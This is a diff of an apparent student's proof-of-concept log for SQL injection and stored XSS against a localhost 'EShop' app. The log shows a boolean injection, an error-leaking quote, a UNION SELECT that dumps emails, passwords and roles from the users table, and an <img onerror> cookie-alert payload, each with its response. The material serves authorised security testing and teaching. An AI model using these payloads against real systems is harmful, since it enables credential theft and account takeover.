@@ -1,7 +1,9 @@
 ========================================================================
 EShop A05 Injection PoC — SQLi + Stored XSS
-Target: http://localhost:3000   Time: 2026-10-23 13:59:26
+Target: http://localhost:3000   Time: 2026-10-23 14:05:53
 Author: Tran Thanh An (23120017). Localhost / authorised test only.
+Note: the XSS case registers a new user each run, so the users table grows
+      and the UNION row count rises between runs (checkpoints are robust to it).
 ========================================================================
 
 [SQLi-0] -  Baseline: normal keyword search
@@ -12,7 +14,7 @@ Author: Tran Thanh An (23120017). Localhost / authorised test only.
 [SQLi-1] #23  Boolean injection ' OR '1'='1  -> dumps whole products table
     GET /api/products?search="' OR '1'='1"
     response: [{"id":1,"name":"iPhone 15 Pro Max","price":30000000,"description":"Điện thoại cao cấp của Apple","imageUrl":"https://placehold.co/300x300/png?text=iPhone+15","category_id":1},{"id":2,"name":"Samsung Galaxy S24 Ultra","p...
-    CHECKPOINT: PASS — returned 5 rows (all products => injection worked)
+    CHECKPOINT: PASS — returned 5 rows (full table = 5 => injection dumped all products)
 
 [SQLi-2] #23/#59  Broken-syntax injection ' -> leaks raw SQLite error (info disclosure)
     GET /api/products?search="'"
@@ -22,12 +24,12 @@ Author: Tran Thanh An (23120017). Localhost / authorised test only.
 [SQLi-3] #23  UNION injection -> exfiltrate email|password|role from users table
     GET /api/products?search="zzz' UNION SELECT id, email || '|' || password || '|' || role, 0, 'pwned', '', 0 FROM users -- "
     response: [{"id":1,"name":"admin@eshop.com|Admin123!|admin","price":0,"description":"pwned","imageUrl":"","category_id":0},{"id":2,"name":"test@eshop.com|Test1234!|user","price":0,"description":"pwned","imageUrl":"","category_id":...
-    CHECKPOINT: PASS — exfiltrated 4 credential rows; admin password present = True
+    CHECKPOINT: PASS — exfiltrated 6 credential rows; admin password present = True
 
-[XSS-1] #25  Stored XSS: register name = <img onerror=...>; server echoes it unescaped
+[XSS-1] #25  Stored self-XSS: register name = <img onerror=...>; server echoes it unescaped (fires in own session)
     POST /api/register name='<img src=x onerror=alert(document.cookie)>' -> HTTP 200
     POST /api/login -> HTTP 200
-    response: {"message":"Login successful","token":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6NSwicm9sZSI6InVzZXIiLCJpYXQiOjE3OTI3Mzg3NjZ9.to196I4Nqx157eI3P_3DeOOdkhwsJGsdlE2BIWAlSYk","user":{"id":5,"name":"<img src=x onerror=aler...
+    response: {"message":"Login successful","token":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6Nywicm9sZSI6InVzZXIiLCJpYXQiOjE3OTI3MzkxNTN9.Y-1edqOcEnhgA6cnVPYjL5dSrt90eHrXxiD1DcgefD0","user":{"id":7,"name":"<img src=x onerror=aler...
     CHECKPOINT: PASS — stored name returned unescaped = True; value='<img src=x onerror=alert(document.cookie)>'
 
 ------------------------------------------------------------------------
